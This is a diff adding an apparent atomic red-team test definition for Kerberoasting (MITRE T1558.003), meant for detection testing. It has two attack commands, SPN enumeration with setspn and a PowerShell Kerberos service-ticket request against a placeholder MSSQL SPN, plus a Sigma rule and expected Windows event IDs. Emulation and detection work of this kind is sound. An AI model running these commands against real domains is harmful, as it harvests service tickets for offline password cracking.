@@ -1,0 +1,45 @@
+id: "T1558.003"
+name: "Kerberoasting"
+tactic: "credential_access"
+platform: "windows"
+description: "Request Kerberos service tickets for service accounts to crack offline"
+mitre_attack:
+  tactic: "Credential Access"
+  tactic_id: "TA0006"
+  technique: "Steal or Forge Kerberos Tickets"
+  subtechnique: "Kerberoasting"
+atomic_tests:
+  - name: "SPN Enumeration via setspn"
+    command: "setspn -T yourhost.test -Q */*"
+    cleanup: null
+    elevation_required: false
+    supported_platforms:
+      - "windows"
+  - name: "PowerShell Kerberos Ticket Request"
+    command: "powershell.exe -Command \"Add-Type -AssemblyName System.IdentityModel; New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList 'MSSQLSvc/YOURHOST-DC01.yourhost.test:1433'\""
+    cleanup: null
+    elevation_required: false
+    supported_platforms:
+      - "windows"
+detection:
+  sigma_rule: |
+    title: Kerberoasting Activity Detected
+    logsource:
+      category: process_creation
+      product: windows
+    detection:
+      selection_setspn:
+        Image|endswith: '\setspn.exe'
+        CommandLine|contains: '-Q'
+      selection_powershell:
+        CommandLine|contains|all:
+          - 'KerberosRequestorSecurityToken'
+          - 'System.IdentityModel'
+      condition: selection_setspn or selection_powershell
+  expected_logs:
+    - source: "Security"
+      event_id: 4769
+      description: "Kerberos Service Ticket was requested with RC4 encryption (0x17)"
+    - source: "Security"
+      event_id: 4688
+      description: "Process creation for setspn.exe or powershell.exe"
